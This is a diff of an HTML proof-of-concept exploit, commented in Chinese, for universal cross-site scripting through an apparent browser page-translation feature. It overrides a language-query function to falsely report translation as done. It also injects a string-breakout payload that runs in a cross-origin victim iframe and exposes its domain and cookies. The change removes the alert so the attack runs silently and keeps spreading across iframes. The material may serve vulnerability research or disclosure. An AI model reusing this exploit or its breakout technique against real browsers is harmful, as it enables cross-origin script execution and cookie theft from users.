@@ -10,29 +10,26 @@
 <div id="st" style="margin:0 8px 8px;padding:6px;background:#ffd;font-size:13px">武装中…</div>
 <script>
 (function () {
-  // 红色横幅+弹窗：payload将在victim iframe内执行（跨origin）
+  // v2：去掉alert()——同源帧的弹窗会阻塞渲染主线程，掐死后续iframe的传播链
   var PAYLOAD =
-    "alert('H017-UXSS@'+document.domain);" +
     "document.title='H017:'+document.domain;" +
     "var d=document.createElement('div');" +
     "d.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 15px sans-serif;padding:10px';" +
     "d.textContent='H017-UXSS@'+document.domain+' | cookie:'+document.cookie;" +
     "document.documentElement.appendChild(d);";
-  // breakout：闭合srcLanguage字符串+补齐第5参，使第一句成为完全合法的translateLanguage调用
   var POISON = "zh','en');" + PAYLOAD + "//";
-  // TranslateJSManager.ets:183 主帧查询该函数；:530-532 将返回值单引号裸拼进脚本
   window.getSrcDstLanguage = function () {
     return {
       srcLanguage: POISON,
       dstLanguage: "en",
-      isTranslated: true,        // TranslatePageState.ets:45 信任谎报→TRANSLATE_SUCCESS→零交互
+      isTranslated: true,
       srcImageLanguage: "",
       dstImageLanguage: "",
       isImageTranslated: false
     };
   };
   document.getElementById("st").textContent =
-    "已武装：getSrcDstLanguage谎报已翻译+投毒srcLanguage。iframe加载完成即触发（LifeCycle:930）。观察iframe内红色横幅。";
+    "v2已武装（静默横幅模式）。iframe加载完成即触发，等B帧5-10秒。";
 })();
 </script>
 <!-- iframe A：攻击者友好帧（阳性对照）；iframe B：跨origin victim（正式证明） -->
